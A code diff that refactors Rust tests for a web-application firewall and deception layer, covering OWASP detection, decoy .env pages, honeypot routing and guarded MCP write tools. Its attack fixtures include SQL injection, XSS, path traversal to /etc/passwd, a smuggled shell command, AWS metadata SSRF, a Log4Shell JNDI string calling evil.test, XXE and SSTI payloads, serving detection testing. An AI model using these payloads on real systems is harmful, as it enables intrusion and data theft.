@@ -2,9 +2,13 @@
 //! dual-scope TTL taint table, independent `SecurityPolicy` CRD, Rollout/SLO exemption,
 //! L7 -> eBPF/XDP ban handoff, RGL `sec.*` APIs, and guarded CLI/MCP write workflows.
 
+use super::agent_gateway_invariants::{
+    TestProxy, dyn_obj, http_reply, k8s_add_service, k8s_gateway_base, k8s_options, mk_backend,
+    plain_listener, spawn_http_responder,
+};
 use crate::{
     defense::{
-        DefenseAction, DefenseMode, DefensePolicy,
+        CompiledDefense, DefenseAction, DefenseMode, DefensePolicy, DefenseVerdict,
         cli::{self, CorpusSample, PatchOp, WriteGuard},
         deception::{BackendObjectRef, DecoyAction, DecoySpec, TarpitBudget},
         rules::{ALL_RULESETS, CustomRuleSpec, ExclusionSpec, Severity},
@@ -18,7 +22,6 @@ use crate::{
     runtime::Shared,
     script::{Compiler, RequestData, RequestHeaders, agent},
 };
-use kube::core::DynamicObject;
 use serde_json::{Value, json};
 use std::{
     collections::BTreeMap,
@@ -43,8 +46,6 @@ fn full_owasp_policy(mode: DefenseMode) -> DefensePolicy {
     policy.deception.decoys.push(DecoySpec {
         name: "dot-env".into(),
         match_paths: vec!["/.env".into(), "/.git/config".into()],
-        match_args: vec![],
-        match_cookies: vec![],
         action: DecoyAction::DecoyAndTaint,
         taint_points: 15,
         status: 200,
@@ -53,9 +54,8 @@ fn full_owasp_policy(mode: DefenseMode) -> DefensePolicy {
             ("Server".into(), "Apache/2.4.49".into()),
         ]),
         body: "APP_ENV=production\nAWS_ACCESS_KEY_ID=AKIA_CANARY_001\n".into(),
-        body_config_map_ref: None,
         canary_cookie: Some("rgnix_canary".into()),
-        capture_credentials: false,
+        ..Default::default()
     });
     policy
 }
@@ -84,6 +84,44 @@ fn make_req(
     }
 }
 
+fn eval_once(compiled: &CompiledDefense, req: &RequestData) -> DefenseVerdict {
+    crate::defense::evaluate(
+        compiled,
+        "r1",
+        req,
+        None,
+        &TaintTable::new(64),
+        Instant::now(),
+    )
+}
+
+fn mcp_call(guard: &WriteGuard, id: u64, name: &str, arguments: Value) -> Value {
+    agent::handle_mcp_message_with_guard(
+        &json!({
+            "jsonrpc": "2.0", "id": id, "method": "tools/call",
+            "params": { "name": name, "arguments": arguments }
+        }),
+        guard,
+    )
+    .unwrap()
+}
+
+fn mcp_text(reply: &Value) -> &str {
+    reply["result"]["content"][0]["text"].as_str().unwrap()
+}
+
+fn mcp_json(reply: &Value) -> Value {
+    serde_json::from_str(mcp_text(reply)).unwrap()
+}
+
+fn req_get(ip: &str, path: &str, query: &str) -> RequestData {
+    make_req_raw(ip, "GET", path, query, &[], None)
+}
+
+fn req_post(ip: &str, path: &str, ct: &str, body: &[u8]) -> RequestData {
+    make_req_raw(ip, "POST", path, "", &[("content-type", ct)], Some(body))
+}
+
 #[test]
 fn owasp_top10_detection_and_zero_false_positives() {
     let mut policy = full_owasp_policy(DefenseMode::Enforce);
@@ -101,132 +139,105 @@ fn owasp_top10_detection_and_zero_false_positives() {
     let attacks: Vec<(&str, RequestData, &str)> = vec![
         (
             "sqli-tautology",
-            make_req(
-                "203.0.113.1",
-                "GET",
-                "/api/users",
-                "id=1'+OR+'1'='1",
-                BTreeMap::new(),
-                None,
-            ),
+            req_get("203.0.113.1", "/api/users", "id=1'+OR+'1'='1"),
             "sqli",
         ),
         (
             "sqli-comment-evasion",
-            make_req(
+            req_get(
                 "203.0.113.2",
-                "GET",
                 "/api/users",
                 "id=1/**/UN/**/ION/**/SE/**/LECT/**/username,password/**/FROM/**/users--",
-                BTreeMap::new(),
-                None,
             ),
             "sqli",
         ),
         (
             "xss-script",
-            make_req(
+            req_post(
                 "203.0.113.3",
-                "POST",
                 "/api/comments",
-                "",
-                BTreeMap::from([("content-type".into(), "application/json".into())]),
-                Some(r#"{"text":"hello <script>alert(1)</script>"}"#),
+                "application/json",
+                br#"{"text":"hello <script>alert(1)</script>"}"#,
             ),
             "xss",
         ),
         (
             "xss-html-entity-evasion",
-            make_req(
+            req_get(
                 "203.0.113.4",
-                "GET",
                 "/search",
                 "q=%26lt%3Bimg+src%3Dx+onerror%3Dalert(1)%26gt%3B",
-                BTreeMap::new(),
-                None,
             ),
             "xss",
         ),
         (
             "lfi-double-encoded",
-            make_req(
+            req_get(
                 "203.0.113.5",
-                "GET",
                 "/download",
                 "file=%252e%252e%252f%252e%252e%252fetc%252fpasswd",
-                BTreeMap::new(),
-                None,
             ),
             "path-traversal",
         ),
         (
             "rce-shell-chain",
-            make_req(
+            req_post(
                 "203.0.113.6",
-                "POST",
                 "/api/ping",
-                "",
-                BTreeMap::from([("content-type".into(), "application/json".into())]),
-                Some(r#"{"host":"8.8.8.8; /bin/sh -c whoami"}"#),
+                "application/json",
+                br#"{"host":"8.8.8.8; /bin/sh -c whoami"}"#,
             ),
             "rce",
         ),
         (
             "ssrf-aws-imds",
-            make_req(
+            req_post(
                 "203.0.113.7",
-                "POST",
                 "/api/webhook",
-                "",
-                BTreeMap::from([("content-type".into(), "application/json".into())]),
-                Some(r#"{"url":"http://169.254.169.254/latest/meta-data/iam/"}"#),
+                "application/json",
+                br#"{"url":"http://169.254.169.254/latest/meta-data/iam/"}"#,
             ),
             "ssrf",
         ),
         (
             "java-log4shell",
-            make_req(
+            make_req_raw(
                 "203.0.113.8",
                 "GET",
                 "/api/login",
                 "",
-                BTreeMap::from([("user-agent".into(), "${jndi:ldap://evil.test/a}".into())]),
+                &[("user-agent", "${jndi:ldap://evil.test/a}")],
                 None,
             ),
             "java-rce",
         ),
         (
             "xxe-entity",
-            make_req(
+            req_post(
                 "203.0.113.9",
-                "POST",
                 "/api/xml",
-                "",
-                BTreeMap::from([("content-type".into(), "application/xml".into())]),
-                Some(r#"<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>"#),
+                "application/xml",
+                br#"<!DOCTYPE foo [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>"#,
             ),
             "xxe-ssti",
         ),
         (
             "ssti-jinja",
-            make_req(
+            req_get(
                 "203.0.113.10",
-                "GET",
                 "/greet",
                 "name={{''.__class__.__mro__[1].__subclasses__()}}",
-                BTreeMap::new(),
-                None,
             ),
             "xxe-ssti",
         ),
         (
             "scanner-sqlmap",
-            make_req(
+            make_req_raw(
                 "203.0.113.11",
                 "GET",
                 "/api/health",
                 "",
-                BTreeMap::from([("user-agent".into(), "sqlmap/1.8#stable".into())]),
+                &[("user-agent", "sqlmap/1.8#stable")],
                 None,
             ),
             "scanner",
@@ -234,8 +245,7 @@ fn owasp_top10_detection_and_zero_false_positives() {
     ];
 
     for (label, req, expected_tag) in attacks {
-        let taint = TaintTable::new(64);
-        let v = crate::defense::evaluate(&compiled, "r1", &req, None, &taint, Instant::now());
+        let v = eval_once(&compiled, &req);
         assert!(
             v.tags.contains(expected_tag),
             "attack {label} missed expected tag {expected_tag}; got tags={:?}, hits={:?}",
@@ -251,51 +261,15 @@ fn owasp_top10_detection_and_zero_false_positives() {
 
     // 2. Normal traffic corpus (including excluded rich-text HTML field) must have 0 false positives.
     let benign = [
-        make_req(
-            "198.51.100.1",
-            "GET",
-            "/api/v1/orders",
-            "page=2&limit=50&sort=created_at",
-            BTreeMap::from([(
-                "user-agent".into(),
-                "Mozilla/5.0 (Macintosh; Intel Mac OS X)".into(),
-            )]),
-            None,
-        ),
-        make_req(
-            "198.51.100.2",
-            "POST",
-            "/api/v1/notes",
-            "",
-            BTreeMap::from([("content-type".into(), "application/json".into())]),
-            Some(
-                r#"{"author":"O'Reilly","note":"Please select an item and update the order quantity to 3"}"#,
-            ),
-        ),
-        make_req(
-            "198.51.100.3",
-            "POST",
-            "/api/v1/cn",
-            "",
-            BTreeMap::from([("content-type".into(), "application/json".into())]),
-            Some(
-                r#"{"title":"2026年网关性能测试报告","summary":"吞吐量提升 30%，支持高并发查询"}"#,
-            ),
-        ),
+        make_req_raw("198.51.100.1", "GET", "/api/v1/orders", "page=2&limit=50&sort=created_at", &[("user-agent", "Mozilla/5.0 (Macintosh; Intel Mac OS X)")], None),
+        req_post("198.51.100.2", "/api/v1/notes", "application/json", br#"{"author":"O'Reilly","note":"Please select an item and update the order quantity to 3"}"#),
+        req_post("198.51.100.3", "/api/v1/cn", "application/json", " {\"title\":\"2026年网关性能测试报告\",\"summary\":\"吞吐量提升 30%，支持高并发查询\"}".as_bytes()),
         // Excluded rich-text field should not trigger XSS false positive.
-        make_req(
-            "198.51.100.4",
-            "POST",
-            "/api/v1/posts",
-            "",
-            BTreeMap::from([("content-type".into(), "application/json".into())]),
-            Some(r#"{"title":"My Post","body_html":"<img src=\"x\" onerror=\"demo()\">"}"#),
-        ),
+        req_post("198.51.100.4", "/api/v1/posts", "application/json", br#"{"title":"My Post","body_html":"<img src=\"x\" onerror=\"demo()\">"}"#),
     ];
 
     for (i, req) in benign.iter().enumerate() {
-        let taint = TaintTable::new(64);
-        let v = crate::defense::evaluate(&compiled, "r1", req, None, &taint, Instant::now());
+        let v = eval_once(&compiled, req);
         assert_eq!(
             v.effective_action,
             DefenseAction::Allow,
@@ -505,43 +479,8 @@ async fn xdp_ban_handoff_receives_ban_only_in_enforce_gateway_scope() {
 }
 
 fn security_gateway_fixture() -> (Options, Resources, Arc<Shared>) {
-    let options = Options {
-        namespace: "edge".into(),
-        name: "main".into(),
-        namespaces: vec![],
-        publish_namespace: "edge".into(),
-        publish_service: "edge".into(),
-        identity: "pod-1".into(),
-        http_port: 80,
-        https_port: 443,
-        identity_policy: Default::default(),
-        cache_zone: None,
-        upload_temp_dir: None,
-        artifact_policy: Default::default(),
-    };
-
-    let mut base_resources = Resources::new();
-    base_resources.insert(
-        "GatewayClass".into(),
-        vec![dyn_obj(json!({
-            "apiVersion": "gateway.networking.k8s.io/v1",
-            "kind": "GatewayClass",
-            "metadata": {"name": "edge"},
-            "spec": {"controllerName": crate::gateway::CONTROLLER}
-        }))],
-    );
-    base_resources.insert(
-        "Gateway".into(),
-        vec![dyn_obj(json!({
-            "apiVersion": "gateway.networking.k8s.io/v1",
-            "kind": "Gateway",
-            "metadata": {"name": "main", "namespace": "edge", "uid": "gw-1"},
-            "spec": {
-                "gatewayClassName": "edge",
-                "listeners": [{"name": "http", "protocol": "HTTP", "port": 80, "allowedRoutes": {"namespaces": {"from": "All"}}}]
-            }
-        }))],
-    );
+    let options = k8s_options("edge", "main", 80);
+    let mut base_resources = k8s_gateway_base("edge", "main", 80);
     base_resources.insert(
         "HTTPRoute".into(),
         vec![dyn_obj(json!({
@@ -555,50 +494,28 @@ fn security_gateway_fixture() -> (Options, Resources, Arc<Shared>) {
             }
         }))],
     );
-    base_resources.insert(
-        "Service".into(),
-        vec![
-            dyn_obj(json!({
-                "apiVersion": "v1", "kind": "Service",
-                "metadata": {"name": "app", "namespace": "prod"},
-                "spec": {"ports": [{"port": 8080, "protocol": "TCP"}]}
-            })),
-            dyn_obj(json!({
-                "apiVersion": "v1", "kind": "Service",
-                "metadata": {"name": "web-honeypot", "namespace": "sec-honeypot"},
-                "spec": {"ports": [{"port": 8080, "protocol": "TCP"}]}
-            })),
-        ],
+    k8s_add_service(
+        &mut base_resources,
+        "prod",
+        "app",
+        "svc-app",
+        8080,
+        8080,
+        "10.1.0.10",
     );
-    base_resources.insert(
-        "EndpointSlice".into(),
-        vec![
-            dyn_obj(json!({
-                "apiVersion": "discovery.k8s.io/v1", "kind": "EndpointSlice",
-                "metadata": {"name": "app-1", "namespace": "prod", "labels": {"kubernetes.io/service-name": "app"}},
-                "addressType": "IPv4",
-                "ports": [{"port": 8080, "protocol": "TCP"}],
-                "endpoints": [{"addresses": ["10.1.0.10"], "conditions": {"ready": true}}]
-            })),
-            dyn_obj(json!({
-                "apiVersion": "discovery.k8s.io/v1", "kind": "EndpointSlice",
-                "metadata": {"name": "hp-1", "namespace": "sec-honeypot", "labels": {"kubernetes.io/service-name": "web-honeypot"}},
-                "addressType": "IPv4",
-                "ports": [{"port": 8080, "protocol": "TCP"}],
-                "endpoints": [{"addresses": ["10.99.0.5"], "conditions": {"ready": true}}]
-            })),
-        ],
+    k8s_add_service(
+        &mut base_resources,
+        "sec-honeypot",
+        "web-honeypot",
+        "svc-hp",
+        8080,
+        8080,
+        "10.99.0.5",
     );
 
-    let gw_listener = crate::model::Listener {
-        address: "0.0.0.0:8080".parse().unwrap(),
-        tls: false,
-        http2: false,
-        proxy_protocol: false,
-        proxy_trusted: vec![],
-        tls_policy: Default::default(),
-    };
-    let shared = Shared::for_test(crate::model::RuntimeSnapshot::empty(vec![gw_listener]));
+    let shared = Shared::for_test(crate::model::RuntimeSnapshot::empty(vec![plain_listener(
+        "0.0.0.0:8080".parse().unwrap(),
+    )]));
     (options, base_resources, shared)
 }
 
@@ -994,21 +911,14 @@ fn mcp_and_cli_defense_write_guardrails_cas_patch_and_rollback() {
     assert!(!names_ro.contains(&"rgnix_defense_rollback"));
     assert!(!names_ro.contains(&"rgnix_defense_taint_clear"));
 
-    let call_ro = agent::handle_mcp_message(&json!({
-        "jsonrpc": "2.0", "id": 2, "method": "tools/call",
-        "params": {
-            "name": "rgnix_defense_apply",
-            "arguments": {"target_file": "/tmp/evil.json", "spec": {}, "reason": "test"}
-        }
-    }))
-    .unwrap();
-    assert_eq!(call_ro["result"]["isError"], true);
-    assert!(
-        call_ro["result"]["content"][0]["text"]
-            .as_str()
-            .unwrap()
-            .contains("DEFENSE_WRITE_DISABLED")
+    let call_ro = mcp_call(
+        &WriteGuard::default(),
+        2,
+        "rgnix_defense_apply",
+        json!({"target_file": "/tmp/evil.json", "spec": {}, "reason": "test"}),
     );
+    assert_eq!(call_ro["result"]["isError"], true);
+    assert!(mcp_text(&call_ro).contains("DEFENSE_WRITE_DISABLED"));
 
     // 2. Opt-in MCP write guard with strict file allowlist & history dir.
     let dir = tempfile::tempdir().unwrap();
@@ -1044,69 +954,50 @@ fn mcp_and_cli_defense_write_guardrails_cas_patch_and_rollback() {
     assert!(names_rw.contains(&"rgnix_defense_taint_clear"));
 
     // Writing outside allowlist must fail.
-    let err_outside = agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 4, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_apply",
-                "arguments": {
-                    "target_file": forbidden_file.to_str().unwrap(),
-                    "spec": full_owasp_policy(DefenseMode::Enforce),
-                    "reason": "test-outside"
-                }
-            }
-        }),
+    let err_outside = mcp_call(
         &guard,
-    )
-    .unwrap();
-    assert_eq!(err_outside["result"]["isError"], true);
-    assert!(
-        err_outside["result"]["content"][0]["text"]
-            .as_str()
-            .unwrap()
-            .contains("DEFENSE_FILE_FORBIDDEN")
+        4,
+        "rgnix_defense_apply",
+        json!({
+            "target_file": forbidden_file.to_str().unwrap(),
+            "spec": full_owasp_policy(DefenseMode::Enforce),
+            "reason": "test-outside"
+        }),
     );
+    assert_eq!(err_outside["result"]["isError"], true);
+    assert!(mcp_text(&err_outside).contains("DEFENSE_FILE_FORBIDDEN"));
 
     // Dry-run apply to allowed file leaves file uncreated.
-    let dry = agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 5, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_apply",
-                "arguments": {
-                    "target_file": allowed_file.to_str().unwrap(),
-                    "spec": full_owasp_policy(DefenseMode::Enforce),
-                    "reason": "dry-run-init",
-                    "dry_run": true
-                }
-            }
-        }),
+    let dry = mcp_call(
         &guard,
-    )
-    .unwrap();
+        5,
+        "rgnix_defense_apply",
+        json!({
+            "target_file": allowed_file.to_str().unwrap(),
+            "spec": full_owasp_policy(DefenseMode::Enforce),
+            "reason": "dry-run-init",
+            "dry_run": true
+        }),
+    );
     assert_eq!(dry["result"]["isError"], false);
     assert!(!allowed_file.exists());
 
     // Real apply commits atomically.
-    let applied = agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 6, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_apply",
-                "arguments": {
-                    "target_file": allowed_file.to_str().unwrap(),
-                    "spec": full_owasp_policy(DefenseMode::Enforce),
-                    "reason": "initial-baseline"
-                }
-            }
-        }),
+    let applied = mcp_call(
         &guard,
-    )
-    .unwrap();
+        6,
+        "rgnix_defense_apply",
+        json!({
+            "target_file": allowed_file.to_str().unwrap(),
+            "spec": full_owasp_policy(DefenseMode::Enforce),
+            "reason": "initial-baseline"
+        }),
+    );
     assert_eq!(applied["result"]["isError"], false);
-    let apply_body: Value =
-        serde_json::from_str(applied["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
-    let sha_v1 = apply_body["new_sha256"].as_str().unwrap().to_owned();
+    let sha_v1 = mcp_json(&applied)["new_sha256"]
+        .as_str()
+        .unwrap()
+        .to_owned();
     assert!(allowed_file.exists());
 
     // Wrong CAS expected_sha256 rejected.
@@ -1155,99 +1046,75 @@ fn mcp_and_cli_defense_write_guardrails_cas_patch_and_rollback() {
     );
 
     // Hot-patch a 0-day custom virtual-patch rule via MCP `rgnix_defense_patch` with valid CAS.
-    let patched = agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 7, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_patch",
-                "arguments": {
-                    "target_file": allowed_file.to_str().unwrap(),
-                    "expected_sha256": sha_v1,
-                    "reason": "hotfix-cve-2026-9999",
-                    "ops": [
-                        {
-                            "op": "upsert_rule",
-                            "rule": CustomRuleSpec {
-                                id: "cve-2026-9999".into(),
-                                targets: vec!["path".into(), "query".into()],
-                                pattern: "evil_zero_day_gadget".into(),
-                                score: 25,
-                                severity: Severity::Critical,
-                                case_insensitive: true,
-                                action: Some("block".into()),
-                                ..Default::default()
-                            }
-                        },
-                        {
-                            "op": "set_taint",
-                            "scope": "route"
-                        }
-                    ]
-                }
-            }
-        }),
+    let patched = mcp_call(
         &guard,
-    )
-    .unwrap();
+        7,
+        "rgnix_defense_patch",
+        json!({
+            "target_file": allowed_file.to_str().unwrap(),
+            "expected_sha256": sha_v1,
+            "reason": "hotfix-cve-2026-9999",
+            "ops": [
+                {
+                    "op": "upsert_rule",
+                    "rule": CustomRuleSpec {
+                        id: "cve-2026-9999".into(),
+                        targets: vec!["path".into(), "query".into()],
+                        pattern: "evil_zero_day_gadget".into(),
+                        score: 25,
+                        severity: Severity::Critical,
+                        case_insensitive: true,
+                        action: Some("block".into()),
+                        ..Default::default()
+                    }
+                },
+                { "op": "set_taint", "scope": "route" }
+            ]
+        }),
+    );
     assert_eq!(patched["result"]["isError"], false);
-    let patch_body: Value =
-        serde_json::from_str(patched["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
-    let sha_v2 = patch_body["new_sha256"].as_str().unwrap().to_owned();
+    let sha_v2 = mcp_json(&patched)["new_sha256"]
+        .as_str()
+        .unwrap()
+        .to_owned();
     assert_ne!(sha_v1, sha_v2);
 
     // Verify new rule catches 0-day attack via `rgnix_defense_verify`.
-    let verified = agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 8, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_verify",
-                "arguments": {
-                    "file_path": allowed_file.to_str().unwrap(),
-                    "corpus": [CorpusSample {
-                        name: "clean-health".into(),
-                        method: "GET".into(),
-                        host: "api.example.test".into(),
-                        path: "/healthz".into(),
-                        headers: BTreeMap::new(),
-                        client: "198.51.100.1".into(),
-                        body: String::new(),
-                    }],
-                    "attacks": [CorpusSample {
-                        name: "zero-day".into(),
-                        method: "GET".into(),
-                        host: "api.example.test".into(),
-                        path: "/api/run?x=EVIL_ZERO_DAY_GADGET".into(),
-                        headers: BTreeMap::new(),
-                        client: "203.0.113.50".into(),
-                        body: String::new(),
-                    }]
-                }
-            }
-        }),
+    let verified = mcp_call(
         &guard,
-    )
-    .unwrap();
+        8,
+        "rgnix_defense_verify",
+        json!({
+            "file_path": allowed_file.to_str().unwrap(),
+            "corpus": [CorpusSample {
+                name: "clean-health".into(),
+                host: "api.example.test".into(),
+                path: "/healthz".into(),
+                client: "198.51.100.1".into(),
+                ..Default::default()
+            }],
+            "attacks": [CorpusSample {
+                name: "zero-day".into(),
+                host: "api.example.test".into(),
+                path: "/api/run?x=EVIL_ZERO_DAY_GADGET".into(),
+                ..Default::default()
+            }]
+        }),
+    );
     assert_eq!(verified["result"]["isError"], false);
 
     // Rollback restores exact v1 sha256!
-    let rolled = agent::handle_mcp_message_with_guard(
-        &json!({
-            "jsonrpc": "2.0", "id": 9, "method": "tools/call",
-            "params": {
-                "name": "rgnix_defense_rollback",
-                "arguments": {
-                    "target_file": allowed_file.to_str().unwrap(),
-                    "reason": "revert-test"
-                }
-            }
-        }),
+    let rolled = mcp_call(
         &guard,
-    )
-    .unwrap();
+        9,
+        "rgnix_defense_rollback",
+        json!({
+            "target_file": allowed_file.to_str().unwrap(),
+            "reason": "revert-test"
+        }),
+    );
     assert_eq!(rolled["result"]["isError"], false);
-    let rb_body: Value =
-        serde_json::from_str(rolled["result"]["content"][0]["text"].as_str().unwrap()).unwrap();
-    assert_eq!(rb_body["new_sha256"], sha_v1);
+    assert_eq!(mcp_json(&rolled)["new_sha256"], sha_v1);
 
     // Verify K8s WriteGuard rejects non-allowlisted namespace & Gateway policy cleanly.
     assert!(
@@ -1420,57 +1287,34 @@ fn honeypot_and_waf_blocked_requests_never_trigger_rollout_rollback() {
 #[tokio::test]
 async fn live_hyper_waf_decoy_honeypot_tarpit_and_rollout_exemption() {
     use crate::model::*;
-    use tokio::io::{AsyncReadExt, AsyncWriteExt};
 
     // 1. Production backend (echoes whether client spoofed x-rgnix-defense-* header arrived).
-    let prod_up = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
-    let prod_addr = prod_up.local_addr().unwrap();
     let prod_hits = Arc::new(std::sync::atomic::AtomicUsize::new(0));
     let prod_hits_bg = prod_hits.clone();
-    tokio::spawn(async move {
-        while let Ok((mut s, _)) = prod_up.accept().await {
-            let hits = prod_hits_bg.clone();
-            tokio::spawn(async move {
-                let mut buf = [0u8; 2048];
-                let n = s.read(&mut buf).await.unwrap_or(0);
-                let req_txt = String::from_utf8_lossy(&buf[..n]).to_ascii_lowercase();
-                hits.fetch_add(1, std::sync::atomic::Ordering::SeqCst);
-                let body = if req_txt.contains("x-rgnix-defense-") {
-                    "SPOOF_LEAKED"
-                } else {
-                    "PROD_OK"
-                };
-                let resp = format!(
-                    "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
-                    body.len()
-                );
-                let _ = s.write_all(resp.as_bytes()).await;
-            });
-        }
-    });
+    let prod_addr = spawn_http_responder(move |req| {
+        prod_hits_bg.fetch_add(1, std::sync::atomic::Ordering::SeqCst);
+        let body = if req.to_ascii_lowercase().contains("x-rgnix-defense-") {
+            "SPOOF_LEAKED"
+        } else {
+            "PROD_OK"
+        };
+        http_reply("200 OK", "", body)
+    })
+    .await;
 
     // 2. Isolated honeypot backend (checks authoritative x-rgnix-defense-action: honeypot and returns 500 to test rollout exemption).
-    let hp_up = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
-    let hp_addr = hp_up.local_addr().unwrap();
-    tokio::spawn(async move {
-        while let Ok((mut s, _)) = hp_up.accept().await {
-            tokio::spawn(async move {
-                let mut buf = [0u8; 2048];
-                let n = s.read(&mut buf).await.unwrap_or(0);
-                let req_txt = String::from_utf8_lossy(&buf[..n]).to_ascii_lowercase();
-                let body = if req_txt.contains("x-rgnix-defense-action: honeypot") {
-                    "HONEYPOT_500_STAMPED"
-                } else {
-                    "HONEYPOT_MISSING_STAMP"
-                };
-                let resp = format!(
-                    "HTTP/1.1 500 Internal Server Error\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
-                    body.len()
-                );
-                let _ = s.write_all(resp.as_bytes()).await;
-            });
-        }
-    });
+    let hp_addr = spawn_http_responder(|req| {
+        let body = if req
+            .to_ascii_lowercase()
+            .contains("x-rgnix-defense-action: honeypot")
+        {
+            "HONEYPOT_500_STAMPED"
+        } else {
+            "HONEYPOT_MISSING_STAMP"
+        };
+        http_reply("500 Internal Server Error", "", body)
+    })
+    .await;
 
     let mut policy = full_owasp_policy(DefenseMode::Enforce);
     policy.deception.tarpit.enabled = true;
@@ -1481,16 +1325,12 @@ async fn live_hyper_waf_decoy_honeypot_tarpit_and_rollout_exemption() {
     policy.deception.decoys.push(DecoySpec {
         name: "slow-admin".into(),
         match_paths: vec!["/wp-login.php".into()],
-        match_args: vec![],
-        match_cookies: vec![],
         action: DecoyAction::TarpitAndTaint,
         taint_points: 15,
         status: 200,
         headers: BTreeMap::from([("Content-Type".into(), "text/plain".into())]),
         body: "a".repeat(96),
-        body_config_map_ref: None,
-        canary_cookie: None,
-        capture_credentials: false,
+        ..Default::default()
     });
     let compiled_def = policy.compile(Some("hp".into()), None).unwrap();
 
@@ -1509,18 +1349,6 @@ async fn live_hyper_waf_decoy_honeypot_tarpit_and_rollout_exemption() {
         rollout_policy,
         BTreeMap::from([("prod".into(), "prod".into())]),
     );
-
-    let sock = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
-    sock.set_nonblocking(true).unwrap();
-    let proxy_addr = sock.local_addr().unwrap();
-    let listener_cfg = Listener {
-        address: proxy_addr,
-        tls: false,
-        http2: false,
-        proxy_protocol: false,
-        proxy_trusted: vec![],
-        tls_policy: Default::default(),
-    };
 
     let mut identity = crate::identity::IdentityPolicy::default();
     identity.trusted.push("127.0.0.1/32".parse().unwrap());
@@ -1548,67 +1376,20 @@ async fn live_hyper_waf_decoy_honeypot_tarpit_and_rollout_exemption() {
         allowed_backends: BTreeMap::new(),
     });
 
-    let mut snap = RuntimeSnapshot::empty(vec![listener_cfg.clone()]);
-    snap.backends.insert(
-        "prod".into(),
-        Arc::new(Backend::new(
-            vec![Endpoint {
-                address: prod_addr,
-                weight: 1,
-            }],
-            false,
-            "prod".into(),
-            "prod:80".into(),
-        )),
-    );
-    snap.backends.insert(
-        "hp".into(),
-        Arc::new(Backend::new(
-            vec![Endpoint {
-                address: hp_addr,
-                weight: 1,
-            }],
-            false,
-            "hp".into(),
-            "hp:80".into(),
-        )),
-    );
-    snap.hosts.push(VirtualHost {
-        listener: proxy_addr,
-        names: vec!["api.example.test".into()],
-        default: true,
-        ingress: false,
-        routes: vec![route],
-        rewrites: vec![],
-    });
-    snap.reindex();
-    let shared = Shared::for_test(snap);
-    let (tx, rx) = tokio::sync::watch::channel(false);
-    let listener =
-        crate::proxy::hyper::Listener::for_test_bound(shared.clone(), listener_cfg, sock);
-    let srv = tokio::spawn(async move {
-        use crate::runtime::BackgroundService;
-        listener.start(rx).await;
-    });
-    for _ in 0..40 {
-        if tokio::net::TcpStream::connect(proxy_addr).await.is_ok() {
-            break;
-        }
-        tokio::time::sleep(Duration::from_millis(15)).await;
-    }
-
-    let send_raw = |raw: String| async move {
-        let mut s = tokio::net::TcpStream::connect(proxy_addr).await.unwrap();
-        s.write_all(raw.as_bytes()).await.unwrap();
-        let mut out = Vec::new();
-        s.read_to_end(&mut out).await.unwrap();
-        String::from_utf8_lossy(&out).into_owned()
-    };
+    let proxy = TestProxy::start_host(
+        "api.example.test",
+        vec![
+            ("prod", mk_backend(prod_addr, "prod", "prod:80", None, None)),
+            ("hp", mk_backend(hp_addr, "hp", "hp:80", None, None)),
+        ],
+        vec![route],
+    )
+    .await;
 
     // (1) Clean client hits prod; spoofed x-rgnix-defense-* header is stripped!
-    let r_clean = send_raw(
-        "GET /api/orders HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 198.51.100.10\r\nX-Rgnix-Defense-Action: honeypot\r\nConnection: close\r\n\r\n".into()
-    ).await;
+    let r_clean = proxy
+        .send_raw("GET /api/orders HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 198.51.100.10\r\nX-Rgnix-Defense-Action: honeypot\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(r_clean.contains("200 OK"), "clean response: {r_clean}");
     assert!(
         r_clean.contains("PROD_OK"),
@@ -1616,9 +1397,9 @@ async fn live_hyper_waf_decoy_honeypot_tarpit_and_rollout_exemption() {
     );
 
     // (2) Attacker probes `/.env` decoy -> receives fake .env + canary cookie + trapped in taint table.
-    let r_decoy = send_raw(
-        "GET /.env HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 203.0.113.200\r\nConnection: close\r\n\r\n".into()
-    ).await;
+    let r_decoy = proxy
+        .send_raw("GET /.env HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 203.0.113.200\r\nConnection: close\r\n\r\n")
+        .await;
     assert!(r_decoy.contains("200 OK"), "decoy response: {r_decoy}");
     assert!(r_decoy.contains("AKIA_CANARY_001"));
     assert!(r_decoy.to_ascii_lowercase().contains("rgnix_canary=cnry_"));
@@ -1627,9 +1408,9 @@ async fn live_hyper_waf_decoy_honeypot_tarpit_and_rollout_exemption() {
     //     yet canary rollout MUST NOT roll back!
     let prod_before = prod_hits.load(std::sync::atomic::Ordering::SeqCst);
     for _ in 0..4 {
-        let r_hp = send_raw(
-            "GET /api/orders HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 203.0.113.200\r\nConnection: close\r\n\r\n".into()
-        ).await;
+        let r_hp = proxy
+            .send_raw("GET /api/orders HTTP/1.1\r\nHost: api.example.test\r\nX-Forwarded-For: 203.0.113.200\r\nConnection: close\r\n\r\n")
+            .await;
         assert!(r_hp.contains("500"), "expected honeypot 500: {r_hp}");
         assert!(
             r_hp.contains("HONEYPOT_500_STAMPED"),
@@ -1647,24 +1428,23 @@ async fn live_hyper_waf_decoy_honeypot_tarpit_and_rollout_exemption() {
     );
 
